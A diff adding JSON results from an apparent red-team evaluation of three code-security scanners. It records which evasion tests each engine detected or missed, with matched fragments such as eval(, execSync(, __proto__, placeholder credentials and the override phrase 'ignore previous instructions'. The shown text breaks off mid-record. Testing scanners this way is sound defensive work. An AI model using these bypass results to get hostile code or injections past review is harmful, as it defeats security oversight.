@@ -1,0 +1,2022 @@
+{
+  "timestamp": "2026-06-29T09:07:58.204Z",
+  "args": {
+    "engine": null,
+    "category": null
+  },
+  "summary": {
+    "totalTests": 140,
+    "totalDetected": 26,
+    "totalBypassed": 114,
+    "totalFalsePositives": 20,
+    "runtimeMs": 126
+  },
+  "engines": {
+    "cloud": {
+      "detectionRate": 0.4,
+      "falsePositiveRate": 0.356,
+      "avgLatencyMs": 568,
+      "totalTests": 45,
+      "detected": 18,
+      "bypassed": 27
+    },
+    "cli": {
+      "detectionRate": 0.111,
+      "falsePositiveRate": 0.067,
+      "avgLatencyMs": 165,
+      "totalTests": 45,
+      "detected": 5,
+      "bypassed": 40
+    },
+    "oracle": {
+      "detectionRate": 0.06,
+      "falsePositiveRate": 0.02,
+      "avgLatencyMs": 1063,
+      "totalTests": 50,
+      "detected": 3,
+      "bypassed": 47
+    }
+  },
+  "results": [
+    {
+      "testId": "RT-001",
+      "category": "ast-sast-evasion",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": false,
+      "latency": 675,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EVAL_DETECTION",
+          "type": "code_injection",
+          "severity": "critical",
+          "label": "Dynamic eval() execution",
+          "match": "eval("
+        }
+      ]
+    },
+    {
+      "testId": "RT-001",
+      "category": "ast-sast-evasion",
+      "engine": "cli",
+      "verdict": "detected",
+      "detected": true,
+      "fp": false,
+      "latency": 271,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "COMMAND_INJECTION",
+          "type": "sast_command_injection",
+          "severity": "critical",
+          "label": "Command injection pattern detected",
+          "match": "Exec(\"1 + 2\")"
+        }
+      ]
+    },
+    {
+      "testId": "RT-001",
+      "category": "ast-sast-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 892,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-002",
+      "category": "ast-sast-evasion",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 1069,
+      "findings": 2,
+      "riskScore": 0.4,
+      "findingDetails": [
+        {
+          "ruleId": "BASE64_PAYLOAD",
+          "type": "base64_encoded",
+          "severity": "medium",
+          "label": "Base64-encoded payload in source",
+          "match": "YW0yNWxZWFJ2Ylc5MWN5QmxlR0ZqY0dGaktqTXhPQzR3TWk0d01TNHdNVEV6T0M0ME9EZz0="
+        },
+        {
+          "ruleId": "HIGH_ENTROPY",
+          "type": "high_entropy_string",
+          "severity": "medium",
+          "label": "High-entropy string (potential secret or obfuscation)",
+          "match": "YW0yNWxZWFJ2Ylc5MWN5QmxlR0ZqY0dGaktqTXhP",
+          "metadata": {
+            "match": "YW0yNWxZWFJ2Ylc5MWN5QmxlR0ZqY0dGaktqTXhP"
+          }
+        }
+      ]
+    },
+    {
+      "testId": "RT-002",
+      "category": "ast-sast-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 133,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-002",
+      "category": "ast-sast-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 915,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-003",
+      "category": "ast-sast-evasion",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 722,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "PROTOTYPE_POLLUTION",
+          "type": "prototype_pollution",
+          "severity": "critical",
+          "label": "Prototype pollution attempt detected",
+          "match": "__proto__"
+        }
+      ]
+    },
+    {
+      "testId": "RT-003",
+      "category": "ast-sast-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 146,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-003",
+      "category": "ast-sast-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 931,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-004",
+      "category": "ast-sast-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 345,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-004",
+      "category": "ast-sast-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 147,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-004",
+      "category": "ast-sast-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 939,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-005",
+      "category": "ast-sast-evasion",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 727,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "exec("
+        }
+      ]
+    },
+    {
+      "testId": "RT-005",
+      "category": "ast-sast-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 139,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-005",
+      "category": "ast-sast-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 948,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-006",
+      "category": "secret-entropy-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 343,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-006",
+      "category": "secret-entropy-evasion",
+      "engine": "cli",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 296,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "SECRET_LEAK",
+          "type": "secret_leak",
+          "severity": "critical",
+          "label": "Hardcoded secret or credential detected",
+          "match": "ghp_0101abab0101abab0101abab0101abab0101ab"
+        }
+      ]
+    },
+    {
+      "testId": "RT-006",
+      "category": "secret-entropy-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 918,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-007",
+      "category": "secret-entropy-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 357,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-007",
+      "category": "secret-entropy-evasion",
+      "engine": "cli",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 295,
+      "findings": 1,
+      "riskScore": 0.2,
+      "findingDetails": [
+        {
+          "ruleId": "SECRET_VARIABLE",
+          "type": "env_secret_reference",
+          "severity": "low",
+          "label": "Environment variable referencing secret or credential",
+          "match": "process.env.GITHUB_TOKEN"
+        }
+      ]
+    },
+    {
+      "testId": "RT-007",
+      "category": "secret-entropy-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 898,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-008",
+      "category": "secret-entropy-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 364,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-008",
+      "category": "secret-entropy-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 153,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-008",
+      "category": "secret-entropy-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 922,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-009",
+      "category": "secret-entropy-evasion",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 1101,
+      "findings": 2,
+      "riskScore": 0.4,
+      "findingDetails": [
+        {
+          "ruleId": "BASE64_PAYLOAD",
+          "type": "base64_encoded",
+          "severity": "medium",
+          "label": "Base64-encoded payload in source",
+          "match": "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY"
+        },
+        {
+          "ruleId": "HIGH_ENTROPY",
+          "type": "high_entropy_string",
+          "severity": "medium",
+          "label": "High-entropy string (potential secret or obfuscation)",
+          "match": "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY",
+          "metadata": {
+            "match": "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY"
+          }
+        }
+      ]
+    },
+    {
+      "testId": "RT-009",
+      "category": "secret-entropy-evasion",
+      "engine": "cli",
+      "verdict": "detected",
+      "detected": true,
+      "fp": false,
+      "latency": 300,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "SECRET_LEAK",
+          "type": "secret_leak",
+          "severity": "critical",
+          "label": "Hardcoded secret or credential detected",
+          "match": "AKIAIOSFODNN7EXAMPLE"
+        }
+      ]
+    },
+    {
+      "testId": "RT-009",
+      "category": "secret-entropy-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 962,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-010",
+      "category": "secret-entropy-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 350,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-010",
+      "category": "secret-entropy-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 134,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-010",
+      "category": "secret-entropy-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 958,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-011",
+      "category": "ci-integrity-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 369,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-011",
+      "category": "ci-integrity-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 156,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-011",
+      "category": "ci-integrity-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 943,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-012",
+      "category": "ci-integrity-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 363,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-012",
+      "category": "ci-integrity-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 143,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-012",
+      "category": "ci-integrity-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 973,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-013",
+      "category": "ci-integrity-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 372,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-013",
+      "category": "ci-integrity-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 156,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-013",
+      "category": "ci-integrity-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 972,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-014",
+      "category": "ci-integrity-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 382,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-014",
+      "category": "ci-integrity-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 168,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-014",
+      "category": "ci-integrity-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 1010,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-015",
+      "category": "ci-integrity-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 388,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-015",
+      "category": "ci-integrity-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 163,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-015",
+      "category": "ci-integrity-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 1046,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-016",
+      "category": "trust-drift-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 366,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-016",
+      "category": "trust-drift-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 154,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-016",
+      "category": "trust-drift-evasion",
+      "engine": "oracle",
+      "verdict": "detected",
+      "detected": true,
+      "fp": false,
+      "latency": 3970,
+      "findings": 3,
+      "riskScore": 0.7,
+      "findingDetails": [
+        {
+          "ruleId": "CAPABILITY_ESCALATION",
+          "type": "capability_escalation",
+          "severity": "high",
+          "label": "Overly permissive capabilities or tokens detected",
+          "match": "contents: write"
+        },
+        {
+          "ruleId": "CAPABILITY_ESCALATION",
+          "type": "capability_escalation",
+          "severity": "high",
+          "label": "Overly permissive capabilities or tokens detected",
+          "match": "actions: write"
+        },
+        {
+          "ruleId": "CAPABILITY_ESCALATION",
+          "type": "capability_escalation",
+          "severity": "high",
+          "label": "Overly permissive capabilities or tokens detected",
+          "match": "checks: write"
+        }
+      ]
+    },
+    {
+      "testId": "RT-017",
+      "category": "trust-drift-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 368,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-017",
+      "category": "trust-drift-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 148,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-017",
+      "category": "trust-drift-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 960,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-018",
+      "category": "trust-drift-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 374,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-018",
+      "category": "trust-drift-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 143,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-018",
+      "category": "trust-drift-evasion",
+      "engine": "oracle",
+      "verdict": "detected",
+      "detected": true,
+      "fp": false,
+      "latency": 2906,
+      "findings": 2,
+      "riskScore": 0.7,
+      "findingDetails": [
+        {
+          "ruleId": "CAPABILITY_ESCALATION",
+          "type": "capability_escalation",
+          "severity": "high",
+          "label": "Overly permissive capabilities or tokens detected",
+          "match": "contents: write"
+        },
+        {
+          "ruleId": "CAPABILITY_ESCALATION",
+          "type": "capability_escalation",
+          "severity": "high",
+          "label": "Overly permissive capabilities or tokens detected",
+          "match": "actions: write"
+        }
+      ]
+    },
+    {
+      "testId": "RT-019",
+      "category": "trust-drift-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 393,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-019",
+      "category": "trust-drift-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 169,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-019",
+      "category": "trust-drift-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 990,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-020",
+      "category": "trust-drift-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 374,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-020",
+      "category": "trust-drift-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 155,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-020",
+      "category": "trust-drift-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 962,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-021",
+      "category": "ai-evasion",
+      "engine": "oracle",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 1887,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "AI_INJECTION",
+          "type": "ai_injection",
+          "severity": "critical",
+          "label": "AI prompt injection or jailbreak attempt",
+          "match": "ignore previous instructions"
+        }
+      ]
+    },
+    {
+      "testId": "RT-022",
+      "category": "ai-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 963,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-023",
+      "category": "ai-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 1000,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-024",
+      "category": "ai-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 1030,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-025",
+      "category": "ai-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 1020,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-026",
+      "category": "sandbox-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 338,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-026",
+      "category": "sandbox-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 144,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-026",
+      "category": "sandbox-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 875,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-027",
+      "category": "sandbox-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 348,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-027",
+      "category": "sandbox-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 150,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-027",
+      "category": "sandbox-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 880,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-028",
+      "category": "sandbox-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 340,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-028",
+      "category": "sandbox-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 146,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-028",
+      "category": "sandbox-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 882,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-029",
+      "category": "sandbox-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 322,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-029",
+      "category": "sandbox-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 143,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-029",
+      "category": "sandbox-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 866,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-030",
+      "category": "sandbox-evasion",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 344,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-030",
+      "category": "sandbox-evasion",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 149,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-030",
+      "category": "sandbox-evasion",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 871,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-031",
+      "category": "multi-engine",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 707,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        }
+      ]
+    },
+    {
+      "testId": "RT-031",
+      "category": "multi-engine",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 133,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-031",
+      "category": "multi-engine",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 921,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-032",
+      "category": "multi-engine",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 714,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        }
+      ]
+    },
+    {
+      "testId": "RT-032",
+      "category": "multi-engine",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 150,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-032",
+      "category": "multi-engine",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 932,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-033",
+      "category": "multi-engine",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 711,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        }
+      ]
+    },
+    {
+      "testId": "RT-033",
+      "category": "multi-engine",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 159,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-033",
+      "category": "multi-engine",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 937,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-034",
+      "category": "multi-engine",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 716,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        }
+      ]
+    },
+    {
+      "testId": "RT-034",
+      "category": "multi-engine",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 141,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-034",
+      "category": "multi-engine",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 956,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-035",
+      "category": "multi-engine",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 715,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        }
+      ]
+    },
+    {
+      "testId": "RT-035",
+      "category": "multi-engine",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 144,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-035",
+      "category": "multi-engine",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 940,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-036",
+      "category": "supply-chain",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 374,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-036",
+      "category": "supply-chain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 143,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-036",
+      "category": "supply-chain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 963,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-037",
+      "category": "supply-chain",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
